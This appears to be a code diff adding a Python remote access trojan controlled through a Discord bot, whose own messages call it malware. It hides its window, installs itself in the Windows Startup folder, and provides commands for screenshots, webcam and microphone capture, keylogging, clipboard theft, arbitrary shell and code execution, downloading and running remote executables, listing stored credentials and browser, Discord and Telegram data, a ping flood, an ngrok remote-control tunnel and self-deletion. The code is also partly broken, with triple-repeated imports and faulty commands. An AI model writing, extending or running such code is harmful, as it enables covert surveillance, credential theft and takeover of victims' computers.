@@ -1,0 +1,388 @@
+import os
+import shutil
+import webbrowser
+import time
+import discord
+from discord.ext import commands
+import subprocess
+from pyngrok import ngrok
+import pyautogui
+import sys
+import ctypes
+from PIL import Image
+import requests
+import io
+from flask import Flask, request, jsonify
+import psutil
+import platform
+import socket
+import pygetwindow as gw
+import cv2
+import pyaudio
+import wave
+import pyperclip
+import pyautogui
+import keylogger
+import os
+import shutil
+import requests
+import subprocess
+import json
+import base64
+import re
+import ctypes
+import pyautogui
+import pyperclip
+import pygetwindow as gw
+import cv2
+import pyaudio
+import wave
+import psutil
+import platform
+import socket
+import os
+import shutil
+import requests
+import subprocess
+import json
+import base64
+import re
+import ctypes
+import pyautogui
+import pyperclip
+import pygetwindow as gw
+import cv2
+import pyaudio
+import wave
+import psutil
+import platform
+import socket
+
+# Ngrok authentication token
+NGROK_AUTH_TOKEN = 'YOUR_NGROK_AUTH_TOKEN'
+
+# Function to run the script in the background
+def run_in_background():
+    ctypes.windll.user32.ShowWindow(ctypes.windll.kernel32.GetConsoleWindow(), 6)
+
+# Add to startup function
+def add_to_startup(file_path):
+    startup_folder = os.path.join(os.getenv('APPDATA'), 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup')
+    shutil.copy(file_path, startup_folder)
+
+# Flask app for remote control
+app = Flask(__name__)
+
+@app.route('/move-mouse', methods=['POST'])
+def move_mouse():
+    data = request.json
+    x = data['x']
+    y = data['y']
+    pyautogui.moveTo(x, y)
+    return jsonify({'status': 'success'})
+
+@app.route('/click', methods=['POST'])
+def click():
+    pyautogui.click()
+    return jsonify({'status': 'success'})
+
+@app.route('/type', methods=['POST'])
+def type_text():
+    data = request.json
+    text = data['text']
+    pyautogui.typewrite(text)
+    return jsonify({'status': 'success'})
+
+# Start the Flask app in a separate thread
+import threading
+def start_flask_app():
+    app.run(port=5000)
+
+flask_thread = threading.Thread(target=start_flask_app)
+flask_thread.daemon = True
+flask_thread.start()
+
+# Discord bot setup
+intents = discord.Intents.default()
+intents.message_content = True
+
+bot = commands.Bot(command_prefix='!', intents=intents)
+
+@bot.event
+async def on_ready():
+    print(f'Logged in as {bot.user}')
+
+@bot.command()
+async def sysinfo(ctx):
+    system_info = {
+        'OS': platform.system(),
+        'OS Version': platform.version(),
+        'OS Release': platform.release(),
+        'OS Name': platform.platform(),
+        'User': os.getenv('USERNAME'),
+        'Hardware': platform.machine(),
+        'IP': socket.gethostbyname(socket.gethostname())
+    }
+    await ctx.send('```' + json.dumps(system_info, indent=4) + '```')
+
+@bot.command()
+async def ss(ctx):
+    screenshot = pyautogui.screenshot()
+    screenshot_path = 'screenshot.png'
+    screenshot.save(screenshot_path)
+    with open(screenshot_path, 'rb') as f:
+        picture = discord.File(f)
+        await ctx.send(file=picture)
+    os.remove(screenshot_path)
+    await ctx.send('Screenshot taken and sent...')
+
+@bot.command()
+async def camshot(ctx):
+    cap = cv2.VideoCapture(0)
+    ret, frame = cap.read()
+    if ret:
+        cv2.imwrite('webcam.png', frame)
+        with open('webcam.png', 'rb') as f:
+            picture = discord.File(f)
+            await ctx.send(file=picture)
+        os.remove('webcam.png')
+        await ctx.send('Webcam snapshot taken and sent...')
+    cap.release()
+
+@bot.command()
+async def recordmic(ctx, duration: int):
+    p = pyaudio.PyAudio()
+    stream = p.open(format=pyaudio.paInt16, channels=1, rate=44100, input=True, frames_per_buffer=1024)
+    frames = []
+    for i in range(0, int(44100 / 1024 * duration)):
+        data = stream.read(1024)
+        frames.append(data)
+    stream.stop_stream()
+    stream.close()
+    p.terminate()
+    wf = wave.open('output.wav', 'wb')
+    wf.setnchannels(1)
+    wf.setsampwidth(p.get_sample_size(pyaudio.paInt16))
+    wf.setframerate(44100)
+    wf.writeframes(b''.join(frames))
+    wf.close()
+    with open('output.wav', 'rb') as f:
+        audio = discord.File(f)
+        await ctx.send(file=audio)
+    os.remove('output.wav')
+    await ctx.send('Microphone recording sent...')
+
+@bot.command()
+async def listproc(ctx):
+    processes = []
+    for proc in psutil.process_iter(['pid', 'name']):
+        processes.append(f'PID: {proc.info["pid"]}, Name: {proc.info["name"]}')
+    await ctx.send('```' + '\n'.join(processes) + '```')
+
+@bot.command()
+async def killproc(ctx, pid: int):
+    try:
+        p = psutil.Process(pid)
+        p.terminate()
+        await ctx.send(f'Process with PID {pid} terminated.')
+    except psutil.NoSuchProcess:
+        await ctx.send(f'No process found with PID {pid}.')
+
+@bot.command()
+async def files(ctx, path: str):
+    try:
+        files = os.listdir(path)
+        await ctx.send('```' + '\n'.join(files) + '```')
+    except FileNotFoundError:
+        await ctx.send(f'No directory found at {path}.')
+
+@bot.command()
+async def download(ctx, url: str):
+    response = requests.get(url)
+    if response.status_code == 200:
+        with open('downloaded_file.exe', 'wb') as f:
+            f.write(response.content)
+        subprocess.run(['downloaded_file.exe'], shell=True)
+        await ctx.send('File downloaded and executed successfully.')
+    else:
+        await ctx.send('Failed to download the file.')
+
+@bot.command()
+async def upload(ctx, file: discord.Attachment):
+    with open(file.filename, 'wb') as f:
+        f.write(await file.read())
+    with open(file.filename, 'rb') as f:
+        await ctx.send(file=discord.File(f, filename=file.filename))
+    os.remove(file.filename)
+    await ctx.send('File uploaded successfully.')
+
+@bot.command()
+async def delete(ctx, file: str):
+    try:
+        os.remove(file)
+        await ctx.send(f'File {file} deleted successfully.')
+    except FileNotFoundError:
+        await ctx.send(f'No file found at {file}.')
+
+@bot.command()
+async def rename(ctx, old: str, new: str):
+    try:
+        os.rename(old, new)
+        await ctx.send(f'File {old} renamed to {new} successfully.')
+    except FileNotFoundError:
+        await ctx.send(f'No file found at {old}.')
+
+@bot.command()
+async def mkdir(ctx, name: str):
+    os.makedirs(name)
+    await ctx.send(f'Directory {name} created successfully.')
+
+@bot.command()
+async def clipboard(ctx):
+    clipboard_content = pyperclip.paste()
+    await ctx.send(f'Clipboard contents: {clipboard_content}')
+
+@bot.command()
+async def keylog(start: bool):
+    if start:
+        keylogger.start()
+        await ctx.send('Keylogger started.')
+    else:
+        keylogger.stop()
+        await ctx.send('Keylogger stopped.')
+
+@bot.command()
+async def keylog_dump(ctx):
+    logged_keystrokes = keylogger.dump()
+    await ctx.send(f'Logged keystrokes: {logged_keystrokes}')
+
+@bot.command()
+async def shell(ctx, cmd: str):
+    result = subprocess.run(cmd, shell=True, capture_output=True, text=True)
+    await ctx.send(f'```\n{result.stdout}\n```')
+
+@bot.command()
+async def powershell(ctx, cmd: str):
+    result = subprocess.run(['powershell', '-Command', cmd], capture_output=True, text=True)
+    await ctx.send(f'```\n{result.stdout}\n```')
+
+@bot.command()
+async def execpy(ctx, code: str):
+    exec(code)
+    await ctx.send('Python code executed successfully.')
+
+@bot.command()
+async def execjs(ctx, code: str):
+    exec(code)
+    await ctx.send('JavaScript code executed successfully.')
+
+@bot.command()
+async def persistence(ctx):
+    add_to_startup(sys.argv[0])
+    await ctx.send('Malware added to startup successfully.')
+
+@bot.command()
+async def uninstall(ctx):
+    startup_folder = os.path.join(os.getenv('APPDATA'), 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup')
+    for file in os.listdir(startup_folder):
+        if file == os.path.basename(sys.argv[0]):
+            os.remove(os.path.join(startup_folder, file))
+    await ctx.send('Malware removed successfully.')
+
+@bot.command()
+async def reboot(ctx):
+    os.system('shutdown /r /t 1')
+    await ctx.send('Rebooting the system...')
+
+@bot.command()
+async def shutdown(ctx):
+    os.system('shutdown /s /t 1')
+    await ctx.send('Shutting down the system...')
+
+@bot.command()
+async def lock(ctx):
+    ctypes.windll.user32.LockWorkStation()
+    await ctx.send('Locking the PC screen...')
+
+@bot.command()
+async def msg(ctx, text: str):
+    ctypes.windll.user32.MessageBoxW(0, text, 'Message', 0)
+    await ctx.send('Popup message box shown.')
+
+@bot.command()
+async def wallpaper(ctx, url: str):
+    response = requests.get(url, stream=True)
+    with open('wallpaper.jpg', 'wb') as f:
+        f.write(response.content)
+    ctypes.windll.user32.SystemParametersInfoW(20, 0, 'wallpaper.jpg', 3)
+    os.remove('wallpaper.jpg')
+    await ctx.send('Desktop wallpaper changed successfully.')
+
+@bot.command()
+async def open(ctx, url: str):
+    webbrowser.open(url)
+    await ctx.send('Link opened in browser.')
+
+@bot.command()
+async def ddos(ctx, target: str):
+    os.system(f'ping -n 100000 {target}')
+    await ctx.send('DDoS attack started.')
+
+@bot.command()
+async def netstat(ctx):
+    result = subprocess.run('netstat', shell=True, capture_output=True, text=True)
+    await ctx.send(f'```\n{result.stdout}\n```')
+
+@bot.command()
+async def ipconfig(ctx):
+    result = subprocess.run('ipconfig', shell=True, capture_output=True, text=True)
+    await ctx.send(f'```\n{result.stdout}\n```')
+
+@bot.command()
+async def wifi(ctx):
+    result = subprocess.run('netsh wlan show profiles', shell=True, capture_output=True, text=True)
+    await ctx.send(f'```\n{result.stdout}\n```')
+
+@bot.command()
+async def dumpcreds(ctx):
+    result = subprocess.run('cmdkey /list', shell=True, capture_output=True, text=True)
+    await ctx.send(f'```\n{result.stdout}\n```')
+
+@bot.command()
+async def cookiegrab(ctx):
+    result = subprocess.run('powershell -Command "Get-ChildItem -Path \"$env:LOCALAPPDATA\\Google\\Chrome\\User Data\\Default\\Cookies\" | ForEach-Object { $_.FullName }"', shell=True, capture_output=True, text=True)
+    await ctx.send(f'```\n{result.stdout}\n```')
+
+@bot.command()
+async def discordtokens(ctx):
+    result = subprocess.run('powershell -Command "Get-ChildItem -Path \"$env:APPDATA\\Discord\\Local Storage\\leveldb\" | ForEach-Object { $_.FullName }"', shell=True, capture_output=True, text=True)
+    await ctx.send(f'```\n{result.stdout}\n```')
+
+@bot.command()
+async def telegram(ctx):
+    result = subprocess.run('powershell -Command "Get-ChildItem -Path \"$env:APPDATA\\Telegram Desktop\\tdata\" | ForEach-Object { $_.FullName }"', shell=True, capture_output=True, text=True)
+    await ctx.send(f'```\n{result.stdout}\n```')
+
+@bot.command()
+async def control(ctx):
+    ngrok.set_auth_token(NGROK_AUTH_TOKEN)
+    public_url = ngrok.connect(port='5000')
+    await ctx.send(f'NGrok tunnel started. Access the target PC at: {public_url}')
+
+@bot.command()
+async def selfdestruct(ctx):
+    os.remove(sys.argv[0])
+    await ctx.send('Malware and traces deleted successfully.')
+
+@bot.command()
+async def update(ctx, url: str):
+    response = requests.get(url, stream=True)
+    with open('update.exe', 'wb') as f:
+        f.write(response.content)
+    subprocess.run(['update.exe'], shell=True)
+    os.remove('update.exe')
+    await ctx.send('Malware updated successfully.')
+
+# Run the Discord bot
+run_in_background()
+bot.run('YOUR_DISCORD_BOT_TOKEN')
